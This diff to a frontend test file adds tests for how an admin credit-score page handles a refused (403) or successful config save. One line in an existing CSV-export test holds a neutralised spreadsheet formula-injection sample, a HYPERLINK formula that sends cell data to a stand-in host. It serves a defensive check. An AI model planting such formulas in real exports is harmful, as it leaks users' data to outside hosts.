@@ -11,9 +11,8 @@ const api = vi.hoisted(() => ({
 }));
 
 vi.mock("@/lib/api/adminModulesApi", () => api);
-vi.mock("react-hot-toast", () => ({
-  default: { error: vi.fn(), success: vi.fn() },
-}));
+const toastSpy = vi.hoisted(() => ({ error: vi.fn(), success: vi.fn() }));
+vi.mock("react-hot-toast", () => ({ default: toastSpy }));
 
 // The real CSV builder runs; only the browser download is captured.
 const csvDownload = vi.hoisted(() => ({ downloadCsv: vi.fn() }));
@@ -132,5 +131,69 @@ describe("CreditScoreManagement CSV export", () => {
       "userId,userName,email,score,tier,lastUpdated",
       'u-1,"\'=HYPERLINK(""https://x.test/?""&C2,""open"")",somchai@example.com,120,bronze,2026-07-01T00:00:00.000Z',
     ]);
+  });
+});
+
+// #5326 review r1 L2: the scoring config is head office's, so the API
+// refuses a region lead or a country admin with 403. The classic page (the
+// credit-score piece off) still offers Edit, so it says why nothing saved.
+describe("CreditScoreManagement config save", () => {
+  it("given the server refuses the save > then its words show as an error and the form stays open", async () => {
+    setViewport(1280);
+    toastSpy.error.mockClear();
+    toastSpy.success.mockClear();
+    api.putCreditScoreConfig.mockReset().mockRejectedValue({
+      status: 403,
+      data: {
+        statusCode: 403,
+        code: "GLOBAL_SETTING_COUNTRY_SCOPED",
+        message:
+          "This setting applies to every country, so only head office can change it. Nothing was saved.",
+      },
+    });
+    const user = userEvent.setup();
+    renderTable();
+    const edit = await screen.findByRole("button", { name: "Edit" });
+    await waitFor(() => expect(edit).toBeEnabled());
+    await user.click(edit);
+    await user.click(screen.getByRole("button", { name: "Save" }));
+
+    await waitFor(() =>
+      expect(toastSpy.error).toHaveBeenCalledWith(
+        "Not saved. This setting applies to every country, so only head office can change it. Nothing was saved.",
+      ),
+    );
+    expect(api.putCreditScoreConfig).toHaveBeenCalledTimes(1);
+    expect(toastSpy.success).not.toHaveBeenCalled();
+    expect(screen.getByRole("button", { name: "Save" })).toBeInTheDocument();
+  });
+
+  it("given the server saves it > then a success toast and the form closes", async () => {
+    setViewport(1280);
+    toastSpy.error.mockClear();
+    toastSpy.success.mockClear();
+    api.putCreditScoreConfig.mockReset().mockResolvedValue({
+      success: true,
+      config: {
+        transactionWeight: 40,
+        referralWeight: 30,
+        membershipWeight: 30,
+        tiers: [{ name: "bronze", min: 0, max: 299 }],
+      },
+    });
+    const user = userEvent.setup();
+    renderTable();
+    const edit = await screen.findByRole("button", { name: "Edit" });
+    await waitFor(() => expect(edit).toBeEnabled());
+    await user.click(edit);
+    await user.click(screen.getByRole("button", { name: "Save" }));
+
+    await waitFor(() =>
+      expect(toastSpy.success).toHaveBeenCalledWith("Config saved"),
+    );
+    expect(toastSpy.error).not.toHaveBeenCalled();
+    expect(
+      await screen.findByRole("button", { name: "Edit" }),
+    ).toBeInTheDocument();
   });
 });
